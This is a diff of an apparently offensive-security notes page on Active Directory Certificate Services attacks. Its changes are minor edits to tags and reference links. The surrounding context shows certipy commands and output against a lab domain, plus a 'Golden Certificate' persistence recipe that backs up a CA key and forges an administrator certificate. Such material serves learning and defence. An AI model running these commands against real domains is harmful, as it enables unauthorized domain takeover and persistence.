@@ -20,9 +20,9 @@
 <meta property="article:author" content="serioton">
 <meta property="article:tag" content="active directory">
 <meta property="article:tag" content="shadow credentials">
-<meta property="article:tag" content="ntlm relay">
 <meta property="article:tag" content="adcs">
 <meta property="article:tag" content="esc1">
+<meta property="article:tag" content="ntlm relay">
 <meta property="article:tag" content="certipy">
 <meta property="article:tag" content="certificate templates">
 <meta property="article:tag" content="esc8">
@@ -91,7 +91,7 @@
     
     <div class="meta facts">
       
-      <a href="/loaf/tags/active-directory/" rel="tag">#active directory</a><a href="/loaf/tags/shadow-credentials/" rel="tag">#shadow credentials</a><a href="/loaf/tags/ntlm-relay/" rel="tag">#ntlm relay</a><a href="/loaf/tags/adcs/" rel="tag">#adcs</a><a href="/loaf/tags/esc1/" rel="tag">#esc1</a><a href="/loaf/tags/certipy/" rel="tag">#certipy</a><a href="/loaf/tags/certificate-templates/" rel="tag">#certificate templates</a><a href="/loaf/tags/esc8/" rel="tag">#esc8</a><a href="/loaf/tags/esc16/" rel="tag">#esc16</a><a href="/loaf/tags/golden-certificate/" rel="tag">#golden certificate</a><a href="/loaf/tags/pkinit/" rel="tag">#pkinit</a>
+      <a href="/loaf/tags/active-directory/" rel="tag">#active directory</a><a href="/loaf/tags/shadow-credentials/" rel="tag">#shadow credentials</a><a href="/loaf/tags/adcs/" rel="tag">#adcs</a><a href="/loaf/tags/esc1/" rel="tag">#esc1</a><a href="/loaf/tags/ntlm-relay/" rel="tag">#ntlm relay</a><a href="/loaf/tags/certipy/" rel="tag">#certipy</a><a href="/loaf/tags/certificate-templates/" rel="tag">#certificate templates</a><a href="/loaf/tags/esc8/" rel="tag">#esc8</a><a href="/loaf/tags/esc16/" rel="tag">#esc16</a><a href="/loaf/tags/golden-certificate/" rel="tag">#golden certificate</a><a href="/loaf/tags/pkinit/" rel="tag">#pkinit</a>
     </div>
     
   </header>
@@ -682,6 +682,7 @@
 
 <figure class="highlight terminal plaintext"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">$ </span>KRB5CCNAME=jaylee.clifton.ccache certipy req -k -target DC01.logging.htb -ca logging-DC01-CA -template UpdateSrv -dns wsus.logging.htb</span><br><span class="line out">Certipy v5.1.0 - by Oliver Lyak (ly4k)</span><br><span class="line out"></span><br><span class="line out">[!] DC host (-dc-host) not specified and Kerberos authentication is used. This might fail</span><br><span class="line out">[!] DNS resolution failed: The DNS query name does not exist: DC01.logging.htb.</span><br><span class="line out">[!] Use -debug to print a stacktrace</span><br><span class="line out">[!] DNS resolution failed: The DNS query name does not exist: LOGGING.HTB.</span><br><span class="line out">[!] Use -debug to print a stacktrace</span><br><span class="line out">[*] Requesting certificate via RPC</span><br><span class="line out">[*] Request ID is 14</span><br><span class="line out">[*] Successfully requested certificate</span><br><span class="line out">[*] Got certificate with DNS Host Name &#x27;wsus.logging.htb&#x27;</span><br><span class="line out">[*] Certificate has no object SID</span><br><span class="line out">[*] Try using -sid to set the object SID or see the wiki for more details</span><br><span class="line out">[*] Saving certificate and private key to &#x27;wsus.pfx&#x27;</span><br><span class="line out">[*] Wrote certificate and private key to &#x27;wsus.pfx&#x27;</span><br></pre></td></tr></table></figure>
 
+<p>Reference: <a target="_blank" rel="noopener" href="https://blog.digitrace.de/2026/01/using-adcs-to-attack-https-enabled-wsus-clients/">Using ADCS to attack HTTPS enabled WSUS clients</a></p>
 <h2 id="Persistence"><a href="#Persistence" class="headerlink" title="Persistence"></a>Persistence</h2><h3 id="Golden-Certificate"><a href="#Golden-Certificate" class="headerlink" title="Golden Certificate"></a>Golden Certificate</h3><p>With admin rights on the CA server, back up the CA certificate and private key, then forge a certificate for any user. Forged certificates keep working after password changes, until the CA certificate is revoked.</p>
 <figure class="highlight terminal plaintext"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">$ </span>certipy ca -u <span class="var">$username</span>@<span class="var">$domain</span> -p <span class="var">$password</span> -dc-ip <span class="var">$dc_ip</span> -target <span class="var">$ca_host</span> -ca <span class="var">$ca</span> -backup</span><br><span class="line cmd"><span class="prompt">$ </span>certipy forge -ca-pfx <span class="var">$ca</span>.pfx -upn administrator@<span class="var">$domain</span> -sid <span class="var">$administrator_sid</span></span><br><span class="line cmd"><span class="prompt">$ </span>certipy auth -pfx administrator_forged.pfx -dc-ip <span class="var">$dc_ip</span></span><br></pre></td></tr></table></figure>
 
@@ -714,12 +715,10 @@
 <li><a target="_blank" rel="noopener" href="https://www.bulletproof.co.uk/blog/abusing-esc13-from-linux">https://www.bulletproof.co.uk/blog/abusing-esc13-from-linux</a></li>
 <li><a target="_blank" rel="noopener" href="https://logan-goins.com/2024-05-04-ADCS/">https://logan-goins.com/2024-05-04-ADCS/</a></li>
 <li><a target="_blank" rel="noopener" href="https://www.tarlogic.com/blog/ad-cs-esc7-attack/">https://www.tarlogic.com/blog/ad-cs-esc7-attack/</a></li>
-<li><a target="_blank" rel="noopener" href="https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-one/">https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-one/</a></li>
-<li><a target="_blank" rel="noopener" href="https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-2/">https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-2/</a></li>
-<li><a target="_blank" rel="noopener" href="https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-3/">https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-3/</a></li>
-<li><a target="_blank" rel="noopener" href="https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-4/">https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-4/</a></li>
+<li>Abusing Active Directory Certificate Services by Black Hills: <a target="_blank" rel="noopener" href="https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-one/">part 1</a>, <a target="_blank" rel="noopener" href="https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-2/">part 2</a>, <a target="_blank" rel="noopener" href="https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-3/">part 3</a>, <a target="_blank" rel="noopener" href="https://www.blackhillsinfosec.com/abusing-active-directory-certificate-services-part-4/">part 4</a></li>
 <li><a target="_blank" rel="noopener" href="https://posts.specterops.io/adcs-esc14-abuse-technique-333a004dc2b9">https://posts.specterops.io/adcs-esc14-abuse-technique-333a004dc2b9</a></li>
 <li><a target="_blank" rel="noopener" href="https://posts.specterops.io/adcs-esc14-abuse-technique-333a004dc2b9#4a82">https://posts.specterops.io/adcs-esc14-abuse-technique-333a004dc2b9#4a82</a></li>
+<li><a target="_blank" rel="noopener" href="https://blog.digitrace.de/2026/01/using-adcs-to-attack-https-enabled-wsus-clients/">https://blog.digitrace.de/2026/01/using-adcs-to-attack-https-enabled-wsus-clients/</a></li>
 <li><a target="_blank" rel="noopener" href="https://sensepost.com/blog/2025/diving-into-ad-cs-exploring-some-common-error-messages/">https://sensepost.com/blog/2025/diving-into-ad-cs-exploring-some-common-error-messages/</a></li>
 <li><a target="_blank" rel="noopener" href="https://0xdf.gitlab.io/">https://0xdf.gitlab.io/</a></li>
 </ul>
